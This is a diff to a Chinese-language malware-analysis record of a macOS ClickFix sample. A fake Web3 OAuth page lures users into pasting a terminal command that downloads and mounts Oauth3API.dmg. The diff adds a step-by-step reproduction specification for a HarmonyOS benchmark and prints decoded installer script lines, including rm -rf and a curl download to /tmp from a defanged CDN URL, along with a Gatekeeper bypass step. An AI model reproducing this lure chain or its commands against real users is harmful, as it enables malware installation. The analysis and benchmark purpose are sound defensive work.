@@ -23,6 +23,8 @@ analysis_depth: static_metadata_plus_beh_boundary
 audit_verified_by: "claude-code/volcengine-deepseek-v4.1-flash"
 audit_verdict: KEEP_REWRITE_EVIDENCE
 audit_date: 2026-12-07
+behavior_5class: "ClickFix·终端粘贴命令诱导"
+harmony_demo_mapping: "ClickFix·终端粘贴命令诱导：ArkWeb 假「Web3 OAuth API 认证」页→点「验证」把命令写入剪贴板→用户在终端模拟器粘贴执行→下载并挂载 Oauth3API.dmg→卷内 shell 释放 $HOME/Applications/installer.app 并从 CDN 把 client_download 拉取到 /tmp。鸿蒙 PC 等效复现：未签名包侧载 + 往应用目录写入 + 在临时目录下载后直接执行。"
 ---
 # [sample] ClickFix_macOS_2026Mar_Oauth3API_ShToDMG_636fa90a（2026-03-21 macOS ClickFix Shell转DMG实样Oauth3API.dmg：221KB借Web3 OAuth API认证诱骗终端命令拉取并挂载恶意镜像）
 
@@ -84,3 +86,29 @@ audit_date: 2026-12-07
 - 落盘文件魔数为 `425a683931415926`（bzip2 的 `BZh91AY&`）而非原生 UDIF/DMG 头，说明实际是 bzip2 包络；原 MD 全程以「221KB 未公证 DMG」描述而未提及压缩包络，`archive_sha256` 也无法由 ground_truth 核验。
 - 原 MD 断言「无代码签名/未公证」，ground_truth 仅显示 `certs=[]`（无证书命中），不足以直接证明 Apple 公证状态。
 <!-- CLAUDE_AUDIT_END -->
+
+---
+
+<!-- HARMONYOS_REPRO_START -->
+## 鸿蒙 PC 复现与行为链还原（Benchmark 构造规格）
+
+- **macOS 五类行为归属**：`ClickFix·终端粘贴命令诱导`
+- **方案 A 归属赛道**：`ClickFix命令诱导`（细分类型：`clickfix_clipboard_lure`）
+- **对应鸿蒙 PC 模拟目标**：ClickFix·终端粘贴命令诱导：ArkWeb 假「Web3 OAuth API 认证」页→点「验证」把命令写入剪贴板→用户在终端模拟器粘贴执行→下载并挂载 Oauth3API.dmg→卷内 shell 释放 $HOME/Applications/installer.app 并从 CDN 把 client_download 拉取到 /tmp。鸿蒙 PC 等效复现：未签名包侧载 + 往应用目录写入 + 在临时目录下载后直接执行。
+- **界面诱骗规格（UI 复现要素）**：诱骗界面不在 DMG 内：静态实测 has_bg_image=false、plists=[]、dmg_strings=[]，卷内没有背景图，也没有伪造的卷标 plist。网页侧标题为「Oauth3API / Web3 OAuth API 认证」（MD 元数据）；逐字的诱骗话术因为 text_preview 为空，无法从静态内容直接得出。[同族参考] 典型 ClickFix 话术为「完成 OAuth API 认证需在终端运行以下命令」+「复制命令」按钮。DMG 内脚本实测只有 echo 'Downloading...' 来伪装安装进度；挂载后 Finder 会把它标为「未验证开发者」，需要右键「打开」绕过 Gatekeeper（pt_dossier attack_pattern M1_DMG_GATEKEEPER_LURE）。
+
+### 端到端可复现行为链（供鸿蒙 PC 模拟实现）
+- Step 1 (投递与入口): 用户被假 Web3 OAuth API 认证页引导，把命令粘贴进 Terminal，命令随即下载并挂载 Oauth3API.dmg（pt_dossier original_file_name 实测）。
+- Step 2 (身份伪装/绕过): 这是一次纯未签名的侧载：DMG 内没有背景图、没有 plist、也没有 Mach-O（has_bg_image=false / plists=[] / inner_machos=[]）；挂载后 Finder 提示未验证开发者，需右键「打开」绕过 Gatekeeper（M1_DMG_GATEKEEPER_LURE）。
+- Step 3 (诱骗界面与交互): 卷内的 shell 包装脚本会 echo 一段 base64，解码后得到第二段 bash 安装器；脚本实测含有 echo 'Downloading...'，用来伪装成正常的安装进度。
+- Step 4 (关键系统API/命令调用): 解码后的脚本实测依次执行：rm -rf "$APP_PATH"，再用 curl -sL 从 hxxps://cdn[.]filestackcontent[.]com/... 把 client_download 下载到 /tmp（base64 在域名中段被 JSON 截断，域名是按前缀还原的）。
+- Step 5 (窃密/持久化/外传): 脚本定义了 BIN_PATH="$APP_PATH/Contents/MacOS/installer"（即 ~/Applications/installer.app 内部）并删除旧安装；载荷落位与后续的窃密、持久化动作落在截断段之后，且 payload 不在 DMG 内（inner_machos=[]），因此按 [同族参考] 的 ClickFix→MacSync/AMOS 链补全。
+
+### 深度静态逆向实证锚点（Mach-O 符号表 / ObjC / 签名 / DMG 内层 / 静态解密）
+- DMG 元数据实测：status=ok、decompressed_bytes=33,591,296、has_bg_image=false、plists=[]、inner_machos=[]、dmg_strings=[]（纯侧载容器，卷内无界面素材与 Mach-O）
+- 卷内脚本 base64 解码实测：APP_DIR="$HOME/Applications"、APP_NAME="installer.app"、BIN_PATH="$APP_PATH/Contents/MacOS/installer"、rm -rf "$APP_PATH"
+- 解码脚本实测含：echo 'Downloading...' 与 curl -sL -o /tmp/client_download "hxxps://cdn[.]filestackcontent[.]com/..."（base64 在 ...ZmlsZXN0YWNrY 处截断）
+- pt_dossier 实测：match_type=exact_sha256、catalog_id=MB-c062（page_tagger_mb_61）、original_file_name=Oauth3API.dmg、attack_patterns=M1_DMG_GATEKEEPER_LURE，verbatim_dialogs=[]
+
+> **静态 vs 动态边界诚实声明**：DMG 卷内 shell 脚本（解码后的 APP_DIR/installer.app、rm -rf、curl 到 /tmp）是本地字节的直接实证；但 base64 在 URL 中段被 JSON 截断，最终 Mach-O 也不在包内（inner_machos=[]），网页诱骗原文以及下游窃密、持久化只能按 ClickFix→DMG 同族动态参考标注。
+<!-- HARMONYOS_REPRO_END -->
